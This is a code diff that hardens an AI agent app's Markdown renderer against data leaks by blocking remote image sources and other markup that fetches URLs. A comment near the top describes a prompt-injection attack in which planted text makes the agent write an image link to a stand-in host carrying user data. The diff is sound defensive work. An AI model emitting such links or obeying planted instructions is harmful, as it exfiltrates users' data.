@@ -5,13 +5,31 @@ import type { ChartData } from "../../agent/lib/chart-spec";
 import { LazyChart } from "@/components/chart/LazyChart";
 import { cn } from "@/lib/utils";
 
-// Links open in the system browser (main process denies in-app navigation).
+/** Only embedded images load: a remote URL would be fetched on render, so text planted in a
+ * document could get the agent to write ![](https://host/?d=<data>) and leak it. */
+const LOCAL_SRC = /^(data:image\/|blob:)/i;
+
 DOMPurify.addHook("afterSanitizeAttributes", (node) => {
+  // Links open in the system browser (main process denies in-app navigation).
   if (node.tagName === "A") {
     node.setAttribute("target", "_blank");
     node.setAttribute("rel", "noopener noreferrer");
   }
+  if (node.tagName === "IMG") {
+    const src = node.getAttribute("src") ?? "";
+    if (!LOCAL_SRC.test(src)) {
+      // Without src nothing is fetched; Chromium shows the alt text instead.
+      node.removeAttribute("src");
+      node.setAttribute("alt", `[图片：${node.getAttribute("alt") || "外部链接未加载"}]`);
+    }
+  }
 });
+
+const PURIFY = {
+  // Other ways markup can load a remote URL.
+  FORBID_TAGS: ["video", "audio", "source", "picture", "track", "iframe", "object", "embed", "link", "style"],
+  FORBID_ATTR: ["style", "srcset", "background", "poster"],
+};
 
 type Segment = { kind: "md"; html: string } | { kind: "chart"; chart: ChartData } | { kind: "code"; text: string };
 
@@ -71,5 +89,5 @@ export function Markdown({ text, className }: { text: string; className?: string
 
 function render(md: string): string {
   if (!md.trim()) return "";
-  return DOMPurify.sanitize(marked.parse(md, { gfm: true, breaks: true }) as string);
+  return DOMPurify.sanitize(marked.parse(md, { gfm: true, breaks: true }) as string, PURIFY);
 }
